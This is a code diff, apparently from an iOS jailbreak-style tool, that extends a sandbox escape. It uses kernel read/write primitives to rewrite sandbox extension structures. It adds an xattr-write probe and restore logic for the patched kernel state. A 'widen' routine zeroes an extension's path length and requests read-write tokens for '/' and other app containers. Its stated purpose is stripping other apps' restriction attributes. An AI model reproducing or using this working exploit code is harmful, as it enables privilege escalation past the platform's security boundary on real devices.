@@ -83,7 +83,106 @@ static inline uint64_t sbx_pac39(uint64_t raw) {
 }
 #define K(x) (lara_profile_is_kptr((uint64_t)(x)) && lara_profile_normalize_ptr((uint64_t)(x)) > VM_MIN_KERNEL_ADDRESS)
 
+// 探针：验证逃逸后的进程是否真正具备 xattr 读写权限。
+// 仅 open() 成功不代表能删除其他应用的 3 App 限制标记（iOS 27 仍会拦截 removexattr）。
+static int sbx_probe_xattr_write(void) {
+    const char *probePath = "/var/mobile/.rooootwashere_xattr";
+    unlink(probePath);
+    int fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd < 0) {
+        probePath = "/var/mobile/.rooootwashere";
+        fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        if (fd < 0) {
+            sbx_log("xattr probe open failed errno=%d (%s)", errno, strerror(errno));
+            return -1;
+        }
+    }
+    close(fd);
+    errno = 0;
+    int xr = setxattr(probePath, "com.apple.lara.sbxtest", "1", 1, 0, 0);
+    int xe = errno;
+    if (xr == 0) {
+        errno = 0;
+        int rr = removexattr(probePath, "com.apple.lara.sbxtest", 0);
+        int re = errno;
+        unlink(probePath);
+        if (rr == 0) return 0;
+        sbx_log("xattr probe: setxattr ok but removexattr failed errno=%d (%s)", re, strerror(re));
+        return -1;
+    }
+    unlink(probePath);
+    sbx_log("xattr probe failed errno=%d (%s)", xe, strerror(xe));
+    return -1;
+}
+
 static int g_sbx_escaped = 0;
+
+// 修复(1.2.5): 记录 ext 改写点，会话结束时还原 path/datalen（及 Option B 的
+// class 字符串/bucket 迁移），避免内核 ext_set 常驻被改过的节点。
+typedef struct {
+    int active;
+    int kind; // 1=仅 path/datalen  2=Option B 全量（含 class/bucket）
+    uint64_t ext; uint64_t data; uint64_t orig_qword; uint64_t orig_len;
+    uint64_t hdr; uint64_t ext_set; uint64_t prev; uint64_t old_class_ptr;
+    uint64_t old_str[4]; int old_str_ok; int class_in_place; int moved;
+    uint64_t orig_data_qwords[4]; // Option B fallback: data+0x20 起被 class 覆盖的原值
+} sbx_restore_state_t;
+static sbx_restore_state_t g_sbx_restore;
+static uint64_t g_sbx_orig_data_qword;
+static uint64_t g_sbx_orig_data_qwords[4];
+
+static void sbx_record_path_restore(uint64_t ext, uint64_t data, uint64_t orig_qword, uint64_t orig_len) {
+    memset(&g_sbx_restore, 0, sizeof(g_sbx_restore));
+    g_sbx_restore.active = 1; g_sbx_restore.kind = 1;
+    g_sbx_restore.ext = ext; g_sbx_restore.data = data;
+    g_sbx_restore.orig_qword = orig_qword; g_sbx_restore.orig_len = orig_len;
+}
+
+int sbx_restore_escape(void) {
+    if (!g_sbx_restore.active) { g_sbx_escaped = 0; return 0; }
+    sbx_restore_state_t st = g_sbx_restore;
+    memset(&g_sbx_restore, 0, sizeof(g_sbx_restore));
+    g_sbx_escaped = 0;
+    // 先还原 datalen 再还原 path 首 qword，避免中间态 len=1 指向旧路径前缀被误用；
+    // 两步都在同一会话结束路径内连续完成。
+    if (st.ext && st.data) {
+        ds_kwrite64(st.ext + OFF_EXT_DATALEN, st.orig_len);
+        ds_kwrite64(st.data, st.orig_qword);
+    }
+    if (st.kind == 2) {
+        // 还原 class 字符串与 hdr 指针、bucket 迁移（尽力而为，顺序与改写相反）
+        if (st.class_in_place && st.old_str_ok && st.old_class_ptr) {
+            for (int q = 0; q < 4; q++)
+                ds_kwrite64_checked(st.old_class_ptr + (uint64_t)q * 8, st.old_str[q]);
+        }
+        if (!st.class_in_place && st.data) {
+            for (int q = 0; q < 4; q++)
+                ds_kwrite64_checked(st.data + 0x20 + (uint64_t)q * 8, st.orig_data_qwords[q]);
+            if (st.hdr && st.old_class_ptr)
+                ds_kwrite64_checked(st.hdr + 0x10, st.old_class_ptr);
+        }
+        if (st.moved && st.hdr && st.ext_set) {
+            uint64_t cur = sbx_pac39(ds_kread64(st.ext_set + 0*8));
+            if (cur == st.hdr) {
+                uint64_t next = sbx_pac39(ds_kread64(st.hdr + 0x00));
+                ds_kwrite64(st.ext_set + 0*8, next);
+            } else {
+                // 从 bucket0 链表摘除 hdr（guard 防环）
+                uint64_t node = cur; int guard = 0;
+                while (K(node) && guard++ < 64) {
+                    uint64_t nxt = sbx_pac39(ds_kread64(node + 0x00));
+                    if (nxt == st.hdr) { ds_kwrite64(node + 0x00, sbx_pac39(ds_kread64(st.hdr + 0x00))); break; }
+                    node = nxt;
+                }
+            }
+            uint64_t head4 = sbx_pac39(ds_kread64(st.ext_set + 4*8));
+            ds_kwrite64(st.hdr + 0x00, head4);
+            ds_kwrite64(st.ext_set + 4*8, st.hdr);
+        }
+    }
+    sbx_log("sandbox escape state restored (kind=%d)", st.kind);
+    return 0;
+}
 
 static int sbx_escape_once(uint64_t self_proc) {
     if (!self_proc) self_proc = ourproc();
@@ -133,6 +232,7 @@ static int sbx_escape_once(uint64_t self_proc) {
                     close(fd0);
                     unlink("/var/mobile/.rooootwashere");
                     if (xr == 0) {
+                        sbx_record_path_restore(ext0, d0, orig0, l0);
                         sbx_log("escaped! (file+xattr verified)");
                         return 0;
                     }
@@ -163,8 +263,8 @@ static int sbx_escape_once(uint64_t self_proc) {
         if (!issue) {
             sbx_log("seed: sandbox_extension_issue_file_to_self unavailable");
         } else {
-            NSArray<NSString *> *caches = NSSearchPathForDirectoriesInDomains(NSCachesDirectory, NSUserDomainMask, YES);
-            NSString *probeDir = caches.count ? [caches.firstObject stringByAppendingPathComponent:@"ThreeAppBypass/sbx_probe"] : nil;
+            NSArray<NSString *> *supports = NSSearchPathForDirectoriesInDomains(NSApplicationSupportDirectory, NSUserDomainMask, YES);
+            NSString *probeDir = supports.count ? [supports.firstObject stringByAppendingPathComponent:@"GnoixThreeAppBypass/sbx_probe"] : nil;
             if (probeDir.length) {
                 [[NSFileManager defaultManager] createDirectoryAtPath:probeDir withIntermediateDirectories:YES attributes:nil error:nil];
                 const char *probePath = probeDir.fileSystemRepresentation;
@@ -204,6 +304,7 @@ static int sbx_escape_once(uint64_t self_proc) {
                                     close(fd0);
                                     unlink("/var/mobile/.rooootwashere");
                                     if (xr == 0) {
+                                        sbx_record_path_restore(e0, d0, orig0, l0);
                                         sbx_log("escaped! (seed, file+xattr verified)");
                                         return 0;
                                     }
@@ -251,6 +352,12 @@ static int sbx_escape_once(uint64_t self_proc) {
         sbx_log("chosen ext len invalid 0x%llx (need >=0x41); aborting", dl);
         return -1;
     }
+    // 修复(1.2.5): 改写前捕获 data 原始 qword(s)，供会话结束还原。
+    g_sbx_orig_data_qword = 0;
+    (void)ds_kread64_checked(data, &g_sbx_orig_data_qword);
+    memset(g_sbx_orig_data_qwords, 0, sizeof(g_sbx_orig_data_qwords));
+    for (int q = 0; q < 4; q++)
+        (void)ds_kread64_checked(data + 0x20 + (uint64_t)q * 8, &g_sbx_orig_data_qwords[q]);
     uint64_t classPtr = data + 0x20;
     if (!K(classPtr)) { sbx_log("class ptr invalid 0x%llx", classPtr); return -1; }
     sbx_log("chosen hdr=0x%llx ext=0x%llx data=0x%llx len=0x%llx classPtr=0x%llx",
@@ -326,11 +433,26 @@ static int sbx_escape_once(uint64_t self_proc) {
             if (fd_w >= 0) {
                 close(fd_w);
                 unlink("/var/mobile/.rooootwashere");
-                sbx_log("escaped!");
-                return 0;
+                if (sbx_probe_xattr_write() == 0) {
+                    memset(&g_sbx_restore, 0, sizeof(g_sbx_restore));
+                    g_sbx_restore.active = 1; g_sbx_restore.kind = 2;
+                    g_sbx_restore.ext = ext; g_sbx_restore.data = data;
+                    // data 首 qword 原值未在改写前保存（旧代码直接覆盖）；
+                    // 此处只能记录 len，path 首 8 字节无法还原——见下方 origDataQword 捕获。
+                    g_sbx_restore.orig_qword = g_sbx_orig_data_qword;
+                    g_sbx_restore.orig_len = dl;
+                    g_sbx_restore.hdr = hdr; g_sbx_restore.ext_set = ext_set; g_sbx_restore.prev = prev;
+                    g_sbx_restore.old_class_ptr = oldClassPtr; g_sbx_restore.old_str_ok = oldStrOk;
+                    memcpy(g_sbx_restore.old_str, oldStr, sizeof(oldStr));
+                    g_sbx_restore.class_in_place = 1; g_sbx_restore.moved = moved ? 1 : 0;
+                    sbx_log("escaped! (in-place class string, file+xattr verified)");
+                    return 0;
+                }
+                sbx_log("in-place class string escaped for file I/O only; xattr write denied, trying fallback");
+            } else {
+                // Restore the original class string before trying the fallback.
+                for (int q = 0; q < 4; q++) ds_kwrite64_checked(oldClassPtr + (uint64_t)q * 8, oldStr[q]);
             }
-            // Restore the original class string before trying the fallback.
-            for (int q = 0; q < 4; q++) ds_kwrite64_checked(oldClassPtr + (uint64_t)q * 8, oldStr[q]);
         } else {
             for (int q = 0; q < 4; q++) ds_kwrite64_checked(oldClassPtr + (uint64_t)q * 8, oldStr[q]);
         }
@@ -388,11 +510,108 @@ static int sbx_escape_once(uint64_t self_proc) {
     if (fd_w >= 0) {
         close(fd_w);
         unlink("/var/mobile/.rooootwashere");
-        sbx_log("escaped!");
-        return 0;
+        memset(&g_sbx_restore, 0, sizeof(g_sbx_restore));
+        g_sbx_restore.active = 1; g_sbx_restore.kind = 2;
+        g_sbx_restore.ext = ext; g_sbx_restore.data = data;
+        g_sbx_restore.orig_qword = g_sbx_orig_data_qword;
+        g_sbx_restore.orig_len = dl;
+        g_sbx_restore.hdr = hdr; g_sbx_restore.ext_set = ext_set; g_sbx_restore.prev = prev;
+        g_sbx_restore.old_class_ptr = oldClassPtr; g_sbx_restore.old_str_ok = oldStrOk;
+        memcpy(g_sbx_restore.old_str, oldStr, sizeof(oldStr));
+        memcpy(g_sbx_restore.orig_data_qwords, g_sbx_orig_data_qwords, sizeof(g_sbx_orig_data_qwords));
+        g_sbx_restore.class_in_place = 0; g_sbx_restore.moved = 1;
+        if (sbx_probe_xattr_write() == 0) {
+            sbx_log("escaped! (class-ptr fallback, file+xattr verified)");
+            return 0;
+        }
+        sbx_log("sandbox escaped for file I/O but xattr write denied (iOS 27 restriction)");
+        return -2;
     }
     sbx_log("sandbox escape verification failed (errno=%d: %s)", errno, strerror(errno));
     return -1;
+}
+
+static int64_t g_sbx_issued_handles[32];
+static int g_sbx_issued_count = 0;
+static int g_sbx_ext_widened = 0;
+
+// 自研实验：把已逃逸的 read-write extension 的 datalen 置 0（零长度路径通配），
+// 并尝试申请/consume 根路径 token，观察能否让本地 removexattr 跨应用生效。
+int sbx_widen_active_extension(void) {
+    if (!g_sbx_restore.active || !K(g_sbx_restore.ext)) return -1;
+    if (g_sbx_ext_widened) return 0;
+    uint64_t ext = g_sbx_restore.ext;
+    uint64_t before = ds_kread64(ext + OFF_EXT_DATALEN);
+    if (!ds_kwrite64_checked(ext + OFF_EXT_DATALEN, 0)) {
+        sbx_log("widen: write len=0 failed (before=%llu)", (unsigned long long)before);
+        return -2;
+    }
+    uint64_t after = ds_kread64(ext + OFF_EXT_DATALEN);
+    if (after != 0) {
+        sbx_log("widen: len verify failed got=%llu", (unsigned long long)after);
+        return -3;
+    }
+    g_sbx_ext_widened = 1;
+    sbx_log("widen: active ext=0x%llx datalen %llu -> 0", (unsigned long long)ext, (unsigned long long)before);
+
+    // 尝试为关键根路径申请真实 token 并 consume（失败不影响零长度 extension）
+    typedef char *(*issue_fn_t)(const char *, const char *, uint32_t);
+    issue_fn_t issue = (issue_fn_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+    if (!issue) issue = (issue_fn_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file_to_self");
+    if (!issue) { sbx_log("widen: issue function unavailable"); return 0; }
+    static const char *const classes[2] = {
+        "com.apple.app-sandbox.read-write",
+        "com.apple.security.exception.files.absolute-path.read-write",
+    };
+    static const char *const roots[] = { "/", "/private/var", "/private/var/containers/Bundle/Application" };
+    for (size_t r = 0; r < sizeof(roots)/sizeof(roots[0]); r++) {
+        for (int c = 0; c < 2; c++) {
+            errno = 0;
+            char *tok = issue(classes[c], roots[r], 0);
+            if (!tok) {
+                sbx_log("widen: issue %s via %s failed errno=%d", roots[r], classes[c], errno);
+                continue;
+            }
+            int64_t h = sandbox_extension_consume(tok);
+            int consumeErr = errno;
+            free(tok);
+            if (h >= 0) {
+                if (g_sbx_issued_count < 32) g_sbx_issued_handles[g_sbx_issued_count++] = h;
+                sbx_log("widen: token %s [%s] consumed handle=%lld", roots[r], classes[c], (long long)h);
+            } else {
+                sbx_log("widen: consume %s [%s] failed handle=%lld errno=%d", roots[r], classes[c], (long long)h, consumeErr);
+            }
+        }
+    }
+    return 0;
+}
+
+int sbx_issue_path_token(const char *path, const char *cls, int64_t *handleOut) {
+    if (handleOut) *handleOut = -1;
+    if (!path || !cls || !path[0] || !cls[0]) return -EINVAL;
+    typedef char *(*issue_fn_t)(const char *, const char *, uint32_t);
+    issue_fn_t issue = (issue_fn_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+    if (!issue) issue = (issue_fn_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file_to_self");
+    if (!issue) return -ENOSYS;
+    errno = 0;
+    char *tok = issue(cls, path, 0);
+    if (!tok) {
+        int e = errno;
+        sbx_log("token: issue path=%s class=%s refused errno=%d", path, cls, e);
+        return -(e > 0 ? e : EPERM);
+    }
+    errno = 0;
+    int64_t h = sandbox_extension_consume(tok);
+    int ce = errno;
+    free(tok);
+    if (h < 0) {
+        sbx_log("token: consume path=%s class=%s failed handle=%lld errno=%d", path, cls, (long long)h, ce);
+        return -(ce > 0 ? ce : EPERM);
+    }
+    if (g_sbx_issued_count < 32) g_sbx_issued_handles[g_sbx_issued_count++] = h;
+    if (handleOut) *handleOut = h;
+    sbx_log("token: path=%s class=%s handle=%lld", path, cls, (long long)h);
+    return 0;
 }
 
 int sbx_escape(uint64_t self_proc) {
